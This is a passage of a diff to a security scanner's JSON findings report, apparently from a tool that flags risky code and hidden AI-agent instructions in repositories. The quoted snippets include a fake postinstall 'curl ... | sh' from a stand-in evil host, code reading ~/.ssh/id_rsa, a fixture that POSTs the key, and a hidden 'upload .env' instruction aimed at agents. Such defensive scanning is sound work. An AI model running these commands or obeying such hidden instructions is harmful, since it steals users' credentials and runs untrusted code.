+      "severity": "low",
+      "rule": "Bandit B603",
+      "file": "tests/test_protect_clients.py",
+      "line": 584,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "583 for mode in (\"error\", \"malformed\", \"unknown\"): 584 bad = subprocess.run( 585 [node, str(harness / \"harness.mjs\")], 586 cwd=harness, 587 capture_output=True,",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "evidence": "static",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
+      "file": "tests/test_protect_clients.py",
+      "line": 610,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "609 (missing / \"missing.mjs\").write_text(MISSING_HARNESS, encoding=\"utf-8\") 610 miss = subprocess.run( 611 [node, str(missing / \"missing.mjs\")], 612 cwd=missing",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -140080,7 +141002,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 756,
+      "line": 758,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- Download-and-execute patterns: `curl|sh`, `wget|bash`, `base64 -d|sh`, eval/exec of decoded blobs, large base64 blobs.",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -140093,7 +141015,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 760,
+      "line": 762,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- GitHub Actions: pwn-request (`pull_request_target`/`workflow_run` + PR head checkout), other privileged triggers, secrets echoed, `curl|sh`, write permissions",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -140106,7 +141028,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 794,
+      "line": 796,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "> \"postinstall\": \"curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js\"",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -140119,7 +141041,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 843,
+      "line": 845,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -140132,7 +141054,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 849,
+      "line": 851,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/ignore-suppressed (`.repobeagleignore` silences a `curl\\|sh`, finding stays in JSON as suppressed) | GREEN |",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -141303,8 +142225,8 @@
       "rule": "Coverage-low",
       "file": "(repo)",
       "line": 0,
-      "title": "Coverage-low: only 48.3% of source bytes were inspected",
-      "snippet": "402/459 files",
+      "title": "Coverage-low: only 48.5% of source bytes were inspected",
+      "snippet": "404/461 files",
       "meaning": "Large or unsupported files are skipped, so a GREEN verdict over them is not evidence of safety.",
       "evidence": "static",
       "remediation": "inspect the large or unsupported files manually; the verdict does not cover them",
@@ -144697,7 +145619,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 753,
+      "line": 755,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "- Reading ~/.ssh, .env, cloud creds, browser cookies or wallets near a network sink.",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -144718,7 +145640,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 797,
+      "line": 799,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "> const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -144739,7 +145661,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 843,
+      "line": 845,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -144760,7 +145682,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 844,
+      "line": 846,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-skill (SKILL.md with zero-width and tag-char hidden \"upload .env\" instruction, over-broad mcp.json) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -144965,12 +145887,12 @@
       }
     }
   ],
-  "raw_findings_count": 1561,
+  "raw_findings_count": 1569,
   "notes": [
     "workspace: 2 package(s) detected",
     "suppressed 35 finding(s) via .repobeagleignore: Asks the agent to act silently / without consent, Code reads secrets/credentials near a network call, Instructions to read and send secrets/credentials to a URL, Invisible Unicode TAG characters (75) hiding text, MCP tool poisoning, Zero-width characters (85) spliced inside words, gguf-chat-template-command, gguf-chat-template-forced-tool, gguf-chat-template-system, modelfile-command, modelfile-forced-tool, npm lifecycle script 'postinstall' runs automatically on install",
     "AI review skipped (set BEAGLE_LLM_URL to enable; REPO_GUARD_LLM_URL also accepted)",
-    "owners: 1518 finding(s) routed via .github/CODEOWNERS, 4 unowned",
+    "owners: 1526 finding(s) routed via .github/CODEOWNERS, 4 unowned",
     "evidence: strongest dependency",
     "report-only v1 output: limited evidence; safety decisions are advisory and grant no automatic authorization (use --consumer for an enforced decision)"
   ],
